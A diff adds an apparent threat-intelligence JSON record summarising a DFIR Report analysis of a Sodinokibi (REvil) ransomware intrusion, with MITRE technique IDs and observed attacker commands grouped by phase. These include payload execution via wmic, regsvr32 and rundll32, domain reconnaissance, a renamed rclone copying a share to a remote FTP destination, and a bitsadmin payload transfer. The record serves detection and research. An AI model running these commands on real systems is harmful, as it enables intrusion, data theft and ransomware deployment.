@@ -1,0 +1,136 @@
+{
+ "id": "2021-03-29-dfir-report-sodinokibi-aka-revil-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Sodinokibi (aka REvil) Ransomware",
+ "url": "https://thedfirreport.com/2021/03/29/sodinokibi-aka-revil-ransomware/",
+ "published": "2021-03-29",
+ "summary": "Intro Sodinokibi (aka REvil) has been one of the most prolific ransomware as a service (RaaS) groups over the last couple years. The ransomware family was purported to be behind the Travelex intrusion and current reports point to an attack against Acer for a reported $50 million ransom demand. In March, we observed an intrusion […]",
+ "techniques": [
+  "T1566.001",
+  "T1204",
+  "T1047",
+  "T1055",
+  "T1482",
+  "T1087.002",
+  "T1082",
+  "T1016",
+  "T1518.001",
+  "T1021.002",
+  "T1021.001",
+  "T1043",
+  "T1071",
+  "T1048.002",
+  "T1486",
+  "T1204.002",
+  "T1059",
+  "T1059.001",
+  "T1053.005",
+  "T1018",
+  "T1218.011"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "Sigma",
+   "title": "Custom rule thanks to @0xThiebaut",
+   "tables": []
+  },
+  {
+   "language": "Sigma",
+   "title": "Custom rule thanks to @lindodapoet_",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic.exe process call create 'regsvr32 -s C:\\Users\\Public\\microsoft.security'",
+   "program": "wmic.exe",
+   "section": "Initial Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe \"C:\\Users\\USERNAME\\AppData\\Local\\Temp\\skull-x64.dat\",update /i:\"DwarfWing\\license.dat\"",
+   "program": "rundll32.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree\\wewouwquge_{A3112501-520A-8F32-871A-380B92917B3D}",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC.exe WMIC /Node:localhost /Namespace:\\\\root\\SecurityCenter2 Path AntiVirusProduct Get * /Format:List",
+   "program": "wmic.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ipconfig.exe ipconfig /all",
+   "program": "ipconfig.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C adfind.exe -f objectcategory=computer -csv name cn OperatingSystem dNSHostName > some.csv",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "svchost.exe --config svchost.conf --progress --no-check-certificate copy \"\\\\ServerName\\C$\\ShareName\" ftp1:/DomainName/FILES/C/ShareName",
+   "program": "svchost.exe",
+   "section": "Collection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\bitsadmin.exe /transfer debjob /download /priority normal \\\\DOMIANCONTROLLER\\c$\\windows\\DOMAINNAME.exe C:\\Windows\\DOMAINNAME.exe",
+   "program": "bitsadmin.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\rundll32.exe\" C:\\Windows\\DomainName.dll,DllRegisterServer",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "Impact"
+  }
+ ]
+}
